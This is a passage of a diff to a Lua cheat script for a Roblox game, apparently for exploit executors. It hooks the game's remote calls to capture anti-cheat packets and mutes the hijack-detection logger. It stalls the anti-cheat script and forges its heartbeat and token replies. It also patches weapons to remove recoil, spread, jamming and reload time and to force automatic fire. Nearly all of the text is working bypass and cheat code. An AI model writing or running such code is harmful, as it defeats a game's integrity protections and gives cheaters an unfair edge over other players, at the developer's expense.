+                    local function muteHijack()
                         pcall(function()
-                            local wrapped = FilterGc({
+                            local wrapped = filtergc("function", {
                                 Upvalues = { "Attempted function hijacking detected. Logged." },
                                 Constants = { ":P" },
-                            }, false)
+                            })
                             if type(wrapped) ~= "table" then
                                 wrapped = { wrapped }
                             end
                             for _, fn in pairs(wrapped) do
                                 if typeof(fn) == "function" then
-                                    local okUps, ups = pcall(debug.getupvalues, fn)
-                                    if okUps and type(ups) == "table" and #ups == 20 then
+                                    local ups = debug.getupvalues(fn)
+                                    if type(ups) == "table" and #ups == 20 then
                                         for _, up in pairs(ups) do
-                                            if typeof(up) == "function" then
-                                                local isLocal = true
-                                                if typeof(islclosure) == "function" then
-                                                    local okIsl, result = pcall(islclosure, up)
-                                                    isLocal = okIsl and result
-                                                end
-                                                if isLocal then
-                                                    local okInner, inner = pcall(debug.getupvalues, up)
-                                                    if okInner and type(inner) == "table" and #inner == 17 then
-                                                        pcall(hookfunction, fn, Wrap(function() end))
-                                                    end
+                                            if typeof(up) == "function" and islclosure(up) then
+                                                local inner = debug.getupvalues(up)
+                                                if type(inner) == "table" and #inner == 17 then
+                                                    hookfunction(fn, Wrap(function() end))
                                                 end
                                             end
                                         end
@@ -612,969 +536,961 @@
                                 end
                             end
                         end)
+                    end
 
-                        local v3020
-                        pcall(function()
-                            for _, fn in pairs(IterFns(FilterGc({ Upvalues = { LocalPlayer }, Source = Source }, false))) do
-                                local uv1 = Uv(fn, 1)
-                                local uv3 = Uv(fn, 3)
-                                if typeof(uv1) == "function" and type(uv3) == "table" then
-                                    v3020 = fn
-                                    break
+                    muteHijack()
+
+                    do
+                        local invokeProto = Instance.new("RemoteFunction")
+                        local oldInvoke
+                        oldInvoke = hookfunction(invokeProto.InvokeServer, Wrap(function(self, ...)
+                            if typeof(self) == "Instance" and #self.Name == 3 then
+                                if not (checkcaller and checkcaller()) then
+                                    CapturePacket(...)
+                                end
+                                if Data.Template then
+                                    Data.LastRemote = tick()
                                 end
                             end
-                        end)
+                            return oldInvoke(self, ...)
+                        end))
 
-                        genv.Hyphon_2102 = Fn2102
-                        genv.Hyphon_2247 = Function_2247
-                        genv.Hyphon_2846 = V5_Function
-                        genv.Hyphon_fake_dec = FakeDec
-                        genv.Hyphon_Encode = Encode
-                        genv.Hyphon_Decode = Decode
-                        genv.Hyphon_Script = Hyphon_Script
-
-                        if typeof(Remote) == "Instance" and typeof(v3020) == "function" then
-                            Remote.OnClientInvoke = function(...)
-                                local a1, _, a3 = ...
-                                if a1 ~= nil then
-                                    local ok, decoded = pcall(Decode, a1, 2982249285729)
-                                    if ok and type(decoded) == "string" then
-                                        Data.TokenTwo = decoded
-                                    else
-                                        ok, decoded = pcall(Decode, a1)
-                                        if ok then
-                                            Data.TokenTwo = decoded
-                                        end
+                        local fireProto = Instance.new("RemoteEvent")
+                        local oldFire
+                        oldFire = hookfunction(fireProto.FireServer, Wrap(function(self, ...)
+                            if typeof(self) == "Instance" and self.Name == "Hyphon_Check" then
+                                Data.LastCheck = tick()
+                                if not (checkcaller and checkcaller()) then
+                                    local a1, a2 = ...
+                                    if a2 ~= nil then
+                                        Data.CheckVersion = a2
+                                    elseif type(a1) == "string" then
+                                        Data.CheckVersion = a1
                                     end
                                 end
+                            end
+                            return oldFire(self, ...)
+                        end))
+                    end
 
-                                local stamp = 0
-                                local mix = math.floor(Workspace:GetServerTimeNow() / 8) % 87 / 78
-                                local seed = math.floor(math.noise(Data.SSL + mix, LocalPlayer.UserId, 0) * 628)
-                                local ok, result = pcall(v3020, seed)
-                                if ok then
-                                    stamp = result
+                    local captureUntil = tick() + 45
+                    repeat
+                        task.wait()
+                    until (Data.Template and Data.LastCheck) or tick() >= captureUntil
+
+                    muteHijack()
+
+                    pcall(function()
+                        loadstring([[
+        local script32
+        if typeof(getnilinstances) == "function" then
+            for _, object in pairs(getnilinstances()) do
+                if object:IsA("Script") and #object.Name == 32 then
+                    script32 = object
+                    break
+                end
+            end
+        end
+        if not script32 then
+            return
+        end
+        local old
+        old = hookfunction(bit32.bxor, function(...)
+            if not checkcaller() and getcallingscript() == script32 then
+                return task.wait(9e9)
+            end
+            return old(...)
+        end)
+                        ]])()
+                    end)
+
+                    if not genv.Hyphon_Script then
+                        genv.Hyphon_Script = FindScript()
+                    end
+
+                    local v3020
+                    for _, fn in pairs(FindAll({ Upvalues = { LocalPlayer }, Source = Source })) do
+                        if typeof(fn) == "function" and typeof(Uv(fn, 1)) == "function" and type(Uv(fn, 3)) == "table" then
+                            v3020 = fn
+                            break
+                        end
+                    end
+
+                    if typeof(Remote) == "Instance" and typeof(v3020) == "function" then
+                        Remote.OnClientInvoke = function(...)
+                            local a1, _, a3 = ...
+                            if a1 ~= nil then
+                                local ok, decoded = pcall(Decode, a1, 2982249285729)
+                                if ok and type(decoded) == "string" then
+                                    Data.TokenTwo = decoded
+                                else
+                                    ok, decoded = pcall(Decode, a1)
+                                    if ok then
+                                        Data.TokenTwo = decoded
+                                    end
                                 end
+                            end
 
-                                return Uv(Fn2102, 26),
-                                    Encode("Hyphon-," .. tostring(math.random(242, 789)) .. "{ Date (Data: " .. tostring(math.random(1, 9)) .. ")"),
-                                    FakeDec(a3 or "", tostring(LocalPlayer.UserId)),
-                                    stamp,
-                                    Encode(tostring(Workspace:GetServerTimeNow())),
-                                    {
-                                        CI = Encode(tostring(tick())),
-                                        TL = GetTablets(),
-                                        GL = nil,
-                                        LS = 3 + game.PlaceVersion,
-                                    }
+                            local stamp = 0
+                            local mix = math.floor(Workspace:GetServerTimeNow() / 8) % 87 / 78
+                            local seed = math.floor(math.noise(Data.SSL + mix, LocalPlayer.UserId, 0) * 628)
+                            local ok, result = pcall(v3020, seed)
+                            if ok then
+                                stamp = result
+                            end
+
+                            return Uv(Fn2102, 26),
+                                Encode("Hyphon-," .. tostring(math.random(242, 789)) .. "{ Date (Data: " .. tostring(math.random(1, 9)) .. ")"),
+                                FakeDec(a3 or "", tostring(LocalPlayer.UserId)),
+                                stamp,
+                                Encode(tostring(Workspace:GetServerTimeNow())),
+                                {
+                                    CI = Encode(tostring(tick())),
+                                    TL = CopyTablets(),
+                                    GL = nil,
+                                    LS = 3 + game.PlaceVersion,
+                                }
+                        end
+                    end
+
+                    task.spawn(function()
+                        while task.wait(9) do
+                            Data.Tablets[1] = tick()
+                            Data.Tablets[2] = tick()
+                        end
+                    end)
+                    task.spawn(function()
+                        while task.wait(10) do
+                            Data.Tablets[3] = tick()
+                        end
+                    end)
+                    task.spawn(function()
+                        while task.wait(4) do
+                            Data.Tablets[4] = tick()
+                        end
+                    end)
+
+                    task.spawn(function()
+                        if typeof(HyphonCheck) ~= "Instance" or Data.CheckVersion == nil then
+                            return
+                        end
+                        task.wait(Remaining(Data.LastCheck, 9))
+                        while true do
+                            pcall(function()
+                                HyphonCheck:FireServer(tick(), Data.CheckVersion)
+                                task.wait(0.1)
+                                HyphonCheck:FireServer()
+                            end)
+                            task.wait(9)
+                        end
+                    end)
+
+                    task.spawn(function()
+                        if typeof(Remote) ~= "Instance" then
+                            return
+                        end
+                        if not Data.Template then
+                            local waitFor = tick() + 20
+                            while not Data.Template and tick() < waitFor do
+                                task.wait(0.1)
                             end
                         end
-
-                        task.spawn(function()
-                            while task.wait(9) do
-                                Tablets[1] = tick()
-                                Tablets[2] = tick()
+                        if not Data.Template then
+                            return
+                        end
+                        task.wait(Remaining(Data.LastRemote, 35))
+                        while true do
+                            Data.Tablets[5] = tick() - 0.5
+                            Data.Tablets[6] = tick()
+                            if type(Data.TokenTwo) ~= "string" then
+                                Data.TokenTwo = Uv(Fn2247, 4)
                             end
-                        end)
-                        task.spawn(function()
-                            while task.wait(10) do
-                                Tablets[3] = tick()
-                            end
-                        end)
-                        task.spawn(function()
-                            while task.wait(4) do
-                                Tablets[4] = tick()
-                            end
-                        end)
-
-                        task.spawn(function()
-                            if typeof(Hyphon_Check) ~= "Instance" then
-                                return
-                            end
-                            if Last_Hyphon_Check then
-                                task.wait(math.max(0, 9 - (tick() - Last_Hyphon_Check)))
-                            end
-                            while true do
+                            local packet = BuildPacket()
+                            if packet then
                                 pcall(function()
-                                    Hyphon_Check:FireServer(tick(), Data.CheckVersion)
-                                    task.wait(0.1)
-                                    Hyphon_Check:FireServer()
+                                    Remote:InvokeServer(packet)
                                 end)
-                                task.wait(9)
                             end
-                        end)
+                            task.wait(35)
+                        end
+                    end)
 
-                        task.spawn(function()
-                            if typeof(Remote) ~= "Instance" then
-                                return
-                            end
-                            if Last_RemoteFunction_Call then
-                                task.wait(math.max(0, 35 - (tick() - Last_RemoteFunction_Call)))
-                            else
-                                task.wait(35)
-                            end
-                            while true do
-                                Tablets[5] = tick() - 0.5
-                                Tablets[6] = tick()
-
-                                local current = tostring(Data.CurrentNumber or "0")
-                                if current == "0" then
-                                    Data.CurrentNumber = "1"
-                                elseif current == "1" then
-                                    Data.CurrentNumber = "2"
-                                else
-                                    Data.CurrentNumber = "0"
+                    pcall(function()
+                        for _, object in pairs(getgc(true)) do
+                            if typeof(object) == "table" and typeof(rawget(object, "Homeless")) == "table" then
+                                if rawget(object.Homeless, "MaxDistance") then
+                                    object.Homeless.MaxDistance = 9e9
                                 end
-
-                                if type(Data.TokenTwo) ~= "string" then
-                                    Data.TokenTwo = Uv(Function_2247, 4)
-                                end
-
-                                pcall(function()
-                                    Remote:InvokeServer({
-                                        Data.TokenOne,
-                                        Data.TokenTwo,
-                                        nil,
-                                        Encode(tostring(Data.CurrentNumber)),
-                                        "Hooks detected: _1__index",
-                                        Data.Sixth,
-                                        "Hooked",
-                                        Encode(tostring(os.time())),
-                                        tick(),
-                                        Data.Tenth,
-                                        Data.TokenFour,
-                                        {
-                                            CurrentTick = Encode(tostring(tick())),
-                                            Tablets = GetTablets(),
-                                        },
-                                        {
-                                            LuaFunction = {
-                                                true,
-                                                function() end,
-                                                string.format(
-                                                    "Players.%s.PlayerGui.%s",
-                                                    LocalPlayer.Name,
-                                                    (Hyphon_Script and Hyphon_Script.Name) or ""
-                                                ),
-                                                2266,
-                                                "",
-                                                0,
-                                                true,
-                                            },
-                                            SSL = Data.SSL,
-                                            ["Metatable code"] = Encode("nil"),
-                                        },
-                                    })
-                                end)
-                                task.wait(35)
                             end
-                        end)
+                        end
+                    end)
 
-                        shared.Emulation_Loaded = true
-                        genv.Emulator_Set = true
-                        genv.HyphonReady = true
+                    shared.Emulation_Loaded = true
+                    genv.Emulator_Set = true
+                    genv.HyphonReady = true
+                end
+            end
+        end
+
+        if genv.HyphonReady then
+            print(string.format("ZS | Emulated in %.2fSeconds", tick() - Emulate_Start))
+        end
+    end
+end
+
+local cloneref = cloneref or function(x)
+    return x
+end
+
+local Players = cloneref(game:GetService("Players"))
+local UserInputService = cloneref(game:GetService("UserInputService"))
+
+local LocalPlayer = Players.LocalPlayer
+if not LocalPlayer then
+    LocalPlayer = Players.PlayerAdded:Wait()
+end
+
+local getthreadidentity = getthreadidentity or syn_getthreadidentity or function()
+    return 0
+end
+local setthreadidentity = setthreadidentity or syn_setthreadidentity or function() end
+local setreadonly = setreadonly or function() end
+
+local Config = {
+    ["Recoil"] = { Enabled = false, Reduce = 0 },
+    ["Force Auto"] = { Enabled = false },
+}
+
+local function RefreshHeldGun()
+    local Character = LocalPlayer.Character
+    if not Character then
+        return
+    end
+    local Tool = Character:FindFirstChildOfClass("Tool")
+    if Tool and Tool:FindFirstChild("Setting") and Config.Modify then
+        Config.Modify(Tool)
+    end
+end
+
+do -- Weapon Modifications (from FullScript)
+    local Gun_Module
+    pcall(function()
+        Gun_Module = require(LocalPlayer.PlayerScripts["Client.Initializer"].Modules.Controllers.GunController)
+    end)
+
+    local Old_States = {}
+    Config.Mod_Table = {}
+
+    local ControllerModule = Gun_Module
+
+    if type(Gun_Module) == "table"
+        and type(Gun_Module.CreateGunTable) == "function"
+        and type(debug.getupvalues) == "function"
+    then
+        local Ok, Upvalues = pcall(debug.getupvalues, Gun_Module.CreateGunTable)
+        if Ok and type(Upvalues) == "table" then
+            for _, Value in pairs(Upvalues) do
+                if type(Value) == "table"
+                    and rawget(Value, "CreateGunTable") == Gun_Module.CreateGunTable
+                    and rawget(Value, "Shoot") == Gun_Module.Shoot
+                then
+                    ControllerModule = Value
+                    break
+                end
+            end
+        end
+    end
+
+    local function GetController()
+        return ControllerModule and ControllerModule.Controller
+    end
+
+    local function ForEachLiveGun(Callback)
+        local Controller = GetController()
+        if not Controller then
+            return
+        end
+
+        local CurrentGun = Controller.CurrentGun
+        if typeof(CurrentGun) == "table" and typeof(CurrentGun.Module) == "table" then
+            Callback(CurrentGun)
+        end
+
+        local GunTables = Controller.GunTables
+        if typeof(GunTables) == "table" then
+            for _, Gun in pairs(GunTables) do
+                if Gun ~= CurrentGun and typeof(Gun) == "table" and typeof(Gun.Module) == "table" then
+                    Callback(Gun)
+                end
+            end
+        end
+    end
+
+    local function WriteLiveModule(Gun, Stat, Value)
+        if Stat == "Auto" then
+            return
+        end
+
+        local Module = Gun.Module
+        if typeof(Module) ~= "table" then
+            return
+        end
+
+        Config.Mod_Table = Gun
+        pcall(setreadonly, Module, false)
+        local Ok = pcall(function()
+            Module[Stat] = Value
+        end)
+        if Ok and Module[Stat] == Value then
+            if Config.AutoAdapter and Config.AutoAdapter.Touch then
+                Config.AutoAdapter:Touch(Gun)
+            end
+            return
+        end
+
+        local Live = table.clone(Module)
+        Live[Stat] = Value
+        Gun.Module = Live
+        if Config.AutoAdapter and Config.AutoAdapter.Touch then
+            Config.AutoAdapter:Touch(Gun)
+        end
+    end
+
+    Config.Mod = LPH_NO_VIRTUALIZE(function(Stat, Value)
+        if Stat == "Auto" then
+            return
+        end
+        local Old_Thread = getthreadidentity()
+        setthreadidentity(3)
+        ForEachLiveGun(function(Gun)
+            WriteLiveModule(Gun, Stat, Value)
+        end)
+        setthreadidentity(Old_Thread)
+    end)
+
+    do
+        local Global = getgenv()
+        local Existing = Global.ValaryAutoMode
+        local Adapter
+
+        if type(Existing) == "table"
+            and Existing.AdapterVersion == "GunController-Auto-v1"
+            and not Existing.Destroyed
+        then
+            Adapter = Existing
+        elseif type(ControllerModule) == "table"
+            and type(ControllerModule.Shoot) == "function"
+            and type(hookfunction) == "function"
+            and type(newcclosure) == "function"
+        then
+            local EncodedModule =
+                "hnZFnHtTtoDuNtDMzPJIpafOjHonMHOeSKywIfPfkLVdjXhHsXSeKyMTW9kdWxl"
+            local EncodedAuto =
+                "JDvXGldCwrlwKOBduLRpOqauDWaHpKmgiXMuHZpXiXEMeRZyEkXxHEGQXV0bw=="
+            local EncodedReplacement =
+                string.rep("A", 55) .. "Q3VzdG9tRXhwbG9zaW9u"
+            local ControllerSource = debug.info(ControllerModule.Shoot, "s")
+
+            local function ValidateDecoder(Candidate)
+                if type(Candidate) ~= "function" then
+                    return false
+                end
+
+                local Ok, Matches = pcall(function()
+                    if debug.info(Candidate, "s") ~= ControllerSource then
+                        return false
+                    end
+
+                    return Candidate(EncodedModule) == "Module"
+                        and Candidate(EncodedAuto) == "Auto"
+                        and Candidate(EncodedReplacement) == "CustomExplosion"
+                end)
+
+                return Ok and Matches == true
+            end
+
+            local Decoder
+
+            if type(getfenv) == "function" then
+                local Ok, Environment = pcall(getfenv, ControllerModule.Shoot)
+                if Ok and type(Environment) == "table" then
+                    local Candidate = rawget(Environment, "c")
+                    if ValidateDecoder(Candidate) then
+                        Decoder = Candidate
                     end
                 end
             end
 
+            if not Decoder and type(getgc) == "function" then
+                for _, Candidate in pairs(getgc()) do
+                    if type(Candidate) ~= "function" then
+                        continue
+                    end
 
-            end
+                    local Ok, Matches = pcall(function()
+                        return debug.info(Candidate, "s") == ControllerSource
+                            and debug.info(Candidate, "n") == "c"
+                    end)
 
-            if genv.HyphonReady then
-                print(string.format("ZS | Emulated in %.2fSeconds", tick() - Emulate_Start))
-            end
-        end
-    end
-
-    local cloneref = cloneref or function(x)
-        return x
-    end
-
-    local Players = cloneref(game:GetService("Players"))
-    local UserInputService = cloneref(game:GetService("UserInputService"))
-
-    local LocalPlayer = Players.LocalPlayer
-    if not LocalPlayer then
-        LocalPlayer = Players.PlayerAdded:Wait()
-    end
-
-    local getthreadidentity = getthreadidentity or syn_getthreadidentity or function()
-        return 0
-    end
-    local setthreadidentity = setthreadidentity or syn_setthreadidentity or function() end
-    local setreadonly = setreadonly or function() end
-
-    local Config = {
-        ["Recoil"] = { Enabled = false, Reduce = 0 },
-        ["Spread"] = { Enabled = false, Reduce = 0 },
-        ["Force Auto"] = { Enabled = false },
-        ["Mode Kurama"] = { Enabled = false },
-        ["No Jam"] = { Enabled = false },
-        ["Instant Reload"] = { Enabled = false },
-        ["Instant Equip"] = { Enabled = false },
-    }
-
-    local function RefreshHeldGun()
-        local Character = LocalPlayer.Character
-        if not Character then
-            return
-        end
-        local Tool = Character:FindFirstChildOfClass("Tool")
-        if Tool and Tool:FindFirstChild("Setting") and Config.Modify then
-            Config.Modify(Tool)
-        end
-    end
-
-    do -- Weapon Modifications (from FullScript)
-        local Gun_Module
-        pcall(function()
-            Gun_Module = require(LocalPlayer.PlayerScripts["Client.Initializer"].Modules.Controllers.GunController)
-        end)
-
-        local Old_States = {}
-        Config.Mod_Table = {}
-
-        local ControllerModule = Gun_Module
-
-        if type(Gun_Module) == "table"
-            and type(Gun_Module.CreateGunTable) == "function"
-            and type(debug.getupvalues) == "function"
-        then
-            local Ok, Upvalues = pcall(debug.getupvalues, Gun_Module.CreateGunTable)
-            if Ok and type(Upvalues) == "table" then
-                for _, Value in pairs(Upvalues) do
-                    if type(Value) == "table"
-                        and rawget(Value, "CreateGunTable") == Gun_Module.CreateGunTable
-                        and rawget(Value, "Shoot") == Gun_Module.Shoot
-                    then
-                        ControllerModule = Value
+                    if Ok and Matches and ValidateDecoder(Candidate) then
+                        Decoder = Candidate
                         break
                     end
                 end
             end
-        end
 
-        local function GetController()
-            return ControllerModule and ControllerModule.Controller
-        end
+            if Decoder then
+                Adapter = {
+                    AdapterVersion = "GunController-Auto-v1",
+                    Enabled = false,
+                    Destroyed = false,
+                }
 
-        local function ForEachLiveGun(Callback)
-            local Controller = GetController()
-            if not Controller then
-                return
-            end
+                local SavedSettings = setmetatable({}, {
+                    __mode = "k",
+                })
 
-            local CurrentGun = Controller.CurrentGun
-            if typeof(CurrentGun) == "table" and typeof(CurrentGun.Module) == "table" then
-                Callback(CurrentGun)
-            end
+                local OriginalDecoder
+                OriginalDecoder = hookfunction(Decoder, newcclosure(function(Value)
+                    if Adapter.Enabled
+                        and not Adapter.Destroyed
+                        and Value == EncodedAuto
+                    then
+                        return OriginalDecoder(EncodedReplacement)
+                    end
 
-            local GunTables = Controller.GunTables
-            if typeof(GunTables) == "table" then
-                for _, Gun in pairs(GunTables) do
-                    if Gun ~= CurrentGun and typeof(Gun) == "table" and typeof(Gun.Module) == "table" then
-                        Callback(Gun)
+                    return OriginalDecoder(Value)
+                end))
+
+                local function ApplyGun(Gun)
+                    if type(Gun) ~= "table" or type(Gun.Module) ~= "table" then
+                        return
+                    end
+
+                    local Saved = SavedSettings[Gun]
+                    if Saved and Gun.Module == Saved.Patched then
+                        return
+                    end
+
+                    local Original = (Saved and Saved.Original) or Gun.Module
+                    local Patched = table.clone(Gun.Module)
+                    Patched.Auto = true
+                    table.freeze(Patched)
+
+                    SavedSettings[Gun] = {
+                        Original = Original,
+                        Patched = Patched,
+                    }
+
+                    Gun.Module = Patched
+                end
+
+                local function ApplyAll()
+                    local Controller = ControllerModule.Controller
+                    if type(Controller) ~= "table" then
+                        return
+                    end
+
+                    if type(Controller.GunTables) == "table" then
+                        for _, Gun in pairs(Controller.GunTables) do
+                            ApplyGun(Gun)
+                        end
+                    end
+
+                    ApplyGun(Controller.CurrentGun)
+                end
+
+                local function RestoreAll()
+                    for Gun, Saved in pairs(SavedSettings) do
+                        if Gun.Module == Saved.Patched then
+                            Gun.Module = Saved.Original
+                        end
+
+                        SavedSettings[Gun] = nil
                     end
                 end
-            end
-        end
 
-        local function WriteLiveModule(Gun, Stat, Value)
-            if Stat == "Auto" then
-                return
-            end
-
-            local Module = Gun.Module
-            if typeof(Module) ~= "table" then
-                return
-            end
-
-            Config.Mod_Table = Gun
-            pcall(setreadonly, Module, false)
-            local Ok = pcall(function()
-                Module[Stat] = Value
-            end)
-            if Ok and Module[Stat] == Value then
-                if Config.AutoAdapter and Config.AutoAdapter.Touch then
-                    Config.AutoAdapter:Touch(Gun)
+                local function WithIdentity(Callback)
+                    local OldThread = getthreadidentity()
+                    setthreadidentity(3)
+                    local Ok, Err = pcall(Callback)
+                    setthreadidentity(OldThread)
+                    return Ok, Err
                 end
-                return
-            end
 
-            local Live = table.clone(Module)
-            Live[Stat] = Value
-            Gun.Module = Live
-            if Config.AutoAdapter and Config.AutoAdapter.Touch then
-                Config.AutoAdapter:Touch(Gun)
-            end
-        end
-
-        Config.Mod = LPH_NO_VIRTUALIZE(function(Stat, Value)
-            if Stat == "Auto" then
-                return
-            end
-            local Old_Thread = getthreadidentity()
-            setthreadidentity(3)
-            ForEachLiveGun(function(Gun)
-                WriteLiveModule(Gun, Stat, Value)
-            end)
-            setthreadidentity(Old_Thread)
-        end)
-
-        do
-            local Global = getgenv()
-            local Existing = Global.ValaryAutoMode
-            local Adapter
-
-            if type(Existing) == "table"
-                and Existing.AdapterVersion == "GunController-Auto-v1"
-                and not Existing.Destroyed
-            then
-                Adapter = Existing
-            elseif type(ControllerModule) == "table"
-                and type(ControllerModule.Shoot) == "function"
-                and type(hookfunction) == "function"
-                and type(newcclosure) == "function"
-            then
-                local EncodedModule =
-                    "hnZFnHtTtoDuNtDMzPJIpafOjHonMHOeSKywIfPfkLVdjXhHsXSeKyMTW9kdWxl"
-                local EncodedAuto =
-                    "JDvXGldCwrlwKOBduLRpOqauDWaHpKmgiXMuHZpXiXEMeRZyEkXxHEGQXV0bw=="
-                local EncodedReplacement =
-                    string.rep("A", 55) .. "Q3VzdG9tRXhwbG9zaW9u"
-                local ControllerSource = debug.info(ControllerModule.Shoot, "s")
-
-                local function ValidateDecoder(Candidate)
-                    if type(Candidate) ~= "function" then
+                function Adapter:Set(State)
+                    if self.Destroyed then
                         return false
                     end
 
-                    local Ok, Matches = pcall(function()
-                        if debug.info(Candidate, "s") ~= ControllerSource then
+                    self.Enabled = State == true
+
+                    if self.Enabled then
+                        local Ok = WithIdentity(ApplyAll)
+                        if not Ok then
+                            self.Enabled = false
+                            WithIdentity(RestoreAll)
                             return false
                         end
+                    else
+                        WithIdentity(RestoreAll)
+                    end
 
-                        return Candidate(EncodedModule) == "Module"
-                            and Candidate(EncodedAuto) == "Auto"
-                            and Candidate(EncodedReplacement) == "CustomExplosion"
-                    end)
-
-                    return Ok and Matches == true
+                    return true
                 end
 
-                local Decoder
+                function Adapter:Get()
+                    return self.Enabled and not self.Destroyed
+                end
 
-                if type(getfenv) == "function" then
-                    local Ok, Environment = pcall(getfenv, ControllerModule.Shoot)
-                    if Ok and type(Environment) == "table" then
-                        local Candidate = rawget(Environment, "c")
-                        if ValidateDecoder(Candidate) then
-                            Decoder = Candidate
-                        end
+                function Adapter:Touch(Gun)
+                    if self.Enabled and not self.Destroyed then
+                        WithIdentity(function()
+                            ApplyGun(Gun)
+                        end)
                     end
                 end
 
-                if not Decoder and type(getgc) == "function" then
-                    for _, Candidate in pairs(getgc()) do
-                        if type(Candidate) ~= "function" then
-                            continue
-                        end
+                function Adapter:Destroy()
+                    if self.Destroyed then
+                        return
+                    end
 
-                        local Ok, Matches = pcall(function()
-                            return debug.info(Candidate, "s") == ControllerSource
-                                and debug.info(Candidate, "n") == "c"
-                        end)
+                    self.Enabled = false
+                    self.Destroyed = true
+                    WithIdentity(RestoreAll)
 
-                        if Ok and Matches and ValidateDecoder(Candidate) then
-                            Decoder = Candidate
+                    if Global.ValaryAutoMode == self then
+                        Global.ValaryAutoMode = nil
+                    end
+                end
+
+                Global.ValaryAutoMode = Adapter
+
+                task.spawn(function()
+                    while not Adapter.Destroyed do
+                        task.wait(0.2)
+
+                        if Adapter.Destroyed then
                             break
                         end
-                    end
-                end
 
-                if Decoder then
-                    Adapter = {
-                        AdapterVersion = "GunController-Auto-v1",
-                        Enabled = false,
-                        Destroyed = false,
-                    }
-
-                    local SavedSettings = setmetatable({}, {
-                        __mode = "k",
-                    })
-
-                    local OriginalDecoder
-                    OriginalDecoder = hookfunction(Decoder, newcclosure(function(Value)
-                        if Adapter.Enabled
-                            and not Adapter.Destroyed
-                            and Value == EncodedAuto
-                        then
-                            return OriginalDecoder(EncodedReplacement)
-                        end
-
-                        return OriginalDecoder(Value)
-                    end))
-
-                    local function ApplyGun(Gun)
-                        if type(Gun) ~= "table" or type(Gun.Module) ~= "table" then
-                            return
-                        end
-
-                        local Saved = SavedSettings[Gun]
-                        if Saved and Gun.Module == Saved.Patched then
-                            return
-                        end
-
-                        local Original = (Saved and Saved.Original) or Gun.Module
-                        local Patched = table.clone(Gun.Module)
-                        Patched.Auto = true
-                        table.freeze(Patched)
-
-                        SavedSettings[Gun] = {
-                            Original = Original,
-                            Patched = Patched,
-                        }
-
-                        Gun.Module = Patched
-                    end
-
-                    local function ApplyAll()
-                        local Controller = ControllerModule.Controller
-                        if type(Controller) ~= "table" then
-                            return
-                        end
-
-                        if type(Controller.GunTables) == "table" then
-                            for _, Gun in pairs(Controller.GunTables) do
-                                ApplyGun(Gun)
-                            end
-                        end
-
-                        ApplyGun(Controller.CurrentGun)
-                    end
-
-                    local function RestoreAll()
-                        for Gun, Saved in pairs(SavedSettings) do
-                            if Gun.Module == Saved.Patched then
-                                Gun.Module = Saved.Original
-                            end
-
-                            SavedSettings[Gun] = nil
-                        end
-                    end
-
-                    local function WithIdentity(Callback)
-                        local OldThread = getthreadidentity()
-                        setthreadidentity(3)
-                        local Ok, Err = pcall(Callback)
-                        setthreadidentity(OldThread)
-                        return Ok, Err
-                    end
-
-                    function Adapter:Set(State)
-                        if self.Destroyed then
-                            return false
-                        end
-
-                        self.Enabled = State == true
-
-                        if self.Enabled then
+                        if Adapter.Enabled then
                             local Ok = WithIdentity(ApplyAll)
                             if not Ok then
-                                self.Enabled = false
+                                Adapter.Enabled = false
                                 WithIdentity(RestoreAll)
-                                return false
-                            end
-                        else
-                            WithIdentity(RestoreAll)
-                        end
-
-                        return true
-                    end
-
-                    function Adapter:Get()
-                        return self.Enabled and not self.Destroyed
-                    end
-
-                    function Adapter:Touch(Gun)
-                        if self.Enabled and not self.Destroyed then
-                            WithIdentity(function()
-                                ApplyGun(Gun)
-                            end)
-                        end
-                    end
-
-                    function Adapter:Destroy()
-                        if self.Destroyed then
-                            return
-                        end
-
-                        self.Enabled = false
-                        self.Destroyed = true
-                        WithIdentity(RestoreAll)
-
-                        if Global.ValaryAutoMode == self then
-                            Global.ValaryAutoMode = nil
-                        end
-                    end
-
-                    Global.ValaryAutoMode = Adapter
-
-                    task.spawn(function()
-                        while not Adapter.Destroyed do
-                            task.wait(0.2)
-
-                            if Adapter.Destroyed then
-                                break
-                            end
-
-                            if Adapter.Enabled then
-                                local Ok = WithIdentity(ApplyAll)
-                                if not Ok then
-                                    Adapter.Enabled = false
-                                    WithIdentity(RestoreAll)
-                                end
                             end
                         end
-                    end)
-                end
+                    end
+                end)
             end
-
-            Config.AutoAdapter = Adapter
         end
 
-        Config.Get = function(DefaultValue, NewValue)
-            NewValue = math.max(0, math.min(100, NewValue))
-            return DefaultValue * (NewValue / 100)
-        end
-
-        Config.Modify = LPH_NO_VIRTUALIZE(function(Child)
-            if Child and Child:IsA("Tool") and Child:FindFirstChild("Setting") and require(Child.Setting).MaxAmmo then
-                local Old_Module = Old_States[tostring(Child)]
-
-                if not Old_States[tostring(Child)] then
-                    Old_States[tostring(Child)] = table.clone(require(Child.Setting))
-                    Old_Module = Old_States[tostring(Child)]
-                end
-
-                if Config["Mode Kurama"].Enabled or Config.Recoil.Enabled then
-                    Config.Mod("Recoil", Config.Get(Old_Module.Recoil, Config.Recoil.Reduce))
-                else
-                    Config.Mod("Recoil", Old_Module.Recoil)
-                end
-
-                if Config["Mode Kurama"].Enabled or Config.Spread.Enabled then
-                    Config.Mod("SpreadX", Config.Get(Old_Module.SpreadX, Config.Spread.Reduce))
-                    Config.Mod("SpreadY", Config.Get(Old_Module.SpreadY, Config.Spread.Reduce))
-                else
-                    Config.Mod("SpreadX", Old_Module.SpreadX)
-                    Config.Mod("SpreadY", Old_Module.SpreadY)
-                end
-
-                if Config["Mode Kurama"].Enabled or Config["No Jam"].Enabled then
-                    Config.Mod("JamChance", 0)
-                else
-                    Config.Mod("JamChance", Old_Module.JamChance)
-                end
-
-                if Config["Mode Kurama"].Enabled or Config["Instant Reload"].Enabled then
-                    Config.Mod("ReloadTime", 0)
-                else
-                    Config.Mod("ReloadTime", Old_Module.ReloadTime)
-                end
-
-                if Config["Mode Kurama"].Enabled or Config["Instant Equip"].Enabled then
-                    Config.Mod("EquippingTime", 0)
-                else
-                    Config.Mod("EquippingTime", Old_Module.EquippingTime)
-                end
-            end
-        end)
-
-        Config.Set_Up = LPH_NO_VIRTUALIZE(function(Character)
-            Character.ChildAdded:Connect(Config.Modify)
-            local Held = Character:FindFirstChildOfClass("Tool")
-            if Held then
-                task.defer(Config.Modify, Held)
-            end
-        end)
-
-        if LocalPlayer.Character then
-            Config.Set_Up(LocalPlayer.Character)
-        end
-
-        LocalPlayer.CharacterAdded:Connect(Config.Set_Up)
+        Config.AutoAdapter = Adapter
     end
 
-    -- UI (AutoFarm Emulated shell)
-    do
-        pcall(function()
-            local Existing = gethui():FindFirstChild("ZalStoreMacro")
-            if Existing then
-                Existing:Destroy()
-            end
-        end)
+    Config.Get = function(DefaultValue, NewValue)
